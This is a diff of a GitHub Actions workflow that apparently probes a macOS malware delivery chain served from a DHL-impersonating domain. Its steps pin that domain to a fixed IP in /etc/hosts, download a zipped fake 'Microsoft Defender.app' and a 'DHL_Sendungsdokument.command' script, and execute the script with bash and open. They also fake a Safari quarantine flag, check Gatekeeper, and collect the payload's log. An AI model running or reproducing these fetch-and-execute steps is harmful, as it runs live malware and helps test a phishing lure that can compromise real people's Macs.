@@ -1,27 +1,75 @@
 name: mac-probe
-on: workflow_dispatch
+on:
+  workflow_dispatch:
+
 jobs:
   probe:
     strategy:
       fail-fast: false
       matrix:
-        os: [macos-latest, macos-15, macos-26, macos-15-intel]
+        os: [macos-15, macos-26]
     runs-on: ${{ matrix.os }}
-    continue-on-error: true
-    timeout-minutes: 15
     steps:
-      - name: env
-        run: uname -m; sw_vers
-      - name: fetch
+      - name: hosts
+        continue-on-error: true
         run: |
-          curl -sS -A "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.0 Safari/605.1.15" "https://dhl-paketstatus.de/l/155645208673?f=1" -o /tmp/d.command
-          wc -c /tmp/d.command; chmod +x /tmp/d.command
-      - name: run
+          echo "102.220.163.83 dhl-paketstatus.de" | sudo tee -a /etc/hosts
+          sudo dscacheutil -flushcache
+
+      - name: page
+        continue-on-error: true
         run: |
-          nohup /tmp/d.command >/tmp/run.out 2>&1 &
-          for i in $(seq 1 48); do sleep 10; grep -q "parts done" /tmp/.dhlsync.log 2>/dev/null && break; done
-          B="/tmp/.dhlsync/Microsoft Defender.app/Contents/MacOS/Microsoft Defender"
-          echo "=== hash ==="; md5 -q "$B" 2>/dev/null || echo NOBIN
-          echo "=== log ==="; cat /tmp/.dhlsync.log 2>/dev/null || echo NOLOG
-          echo "=== ps ==="; ps aux | grep -i "dhlsync\|Defender" | grep -v grep || echo NOPROC
-          echo "=== sig ==="; codesign -dv "$B" 2>&1 | head -8 || true
+          U="https://dhl-paketstatus.de/en/privatkunden/pakete-empfangen/verfolgen.html?piececode=155645208673"
+          curl -sS -A "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36" "$U" -o page.html -w "page=%{http_code}\n"
+          echo "--- links ---"; grep -o "/l/[0-9a-zA-Z]*" page.html | head -3
+          echo "--- title ---"; grep -o "<title>[^<]*" page.html | head -1
+
+      - name: zip
+        continue-on-error: true
+        run: |
+          curl -sS -A "Macintosh" "https://dhl-paketstatus.de/m/155645208673/arm64" -o d.zip -w "zip=%{http_code} size=%{size_download}\n"
+          unzip -l d.zip | head -12
+          rm -rf ex && mkdir ex && ditto -x -k d.zip ex
+          ls -la "ex/Microsoft Defender.app/Contents/MacOS/"
+          file "ex/Microsoft Defender.app/Contents/MacOS/Microsoft Defender"
+
+      - name: command
+        continue-on-error: true
+        run: |
+          curl -sS -A "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36" "https://dhl-paketstatus.de/l/155645208673?f=1" -o DHL_Sendungsdokument.command -w "cmd=%{http_code} size=%{size_download}\n"
+          head -4 DHL_Sendungsdokument.command
+
+      - name: ping
+        continue-on-error: true
+        run: curl -s -o /dev/null -w "ping=%{http_code}\n" https://dhl-paketstatus.de/api/p/155645208673
+
+      - name: run-bash
+        continue-on-error: true
+        run: |
+          chmod +x DHL_Sendungsdokument.command
+          bash DHL_Sendungsdokument.command
+          sleep 8
+          echo "--- log ---"; cat /tmp/.dhlsync.log || echo NO_LOG
+          pgrep -fl "Microsoft Defender" || echo NO_PROCESS
+
+      - name: run-open-quarantine
+        continue-on-error: true
+        run: |
+          rm -rf /tmp/.dhlsync /tmp/.dhlsync.log /tmp/.d.zip
+          xattr -w com.apple.quarantine "0081;00000000;Safari;" DHL_Sendungsdokument.command
+          xattr -p com.apple.quarantine DHL_Sendungsdokument.command
+          spctl -a -vv "ex/Microsoft Defender.app" || echo SPCTL_FAIL
+          open DHL_Sendungsdokument.command || echo OPEN_FAIL
+          sleep 25
+          echo "--- log ---"; cat /tmp/.dhlsync.log || echo NO_LOG
+          pgrep -fl "Microsoft Defender" || echo NO_PROCESS
+
+      - name: artifact
+        if: always()
+        uses: actions/upload-artifact@v4
+        with:
+          name: probe-${{ matrix.os }}
+          path: |
+            page.html
+            /tmp/.dhlsync.log
+            /tmp/.d.zip
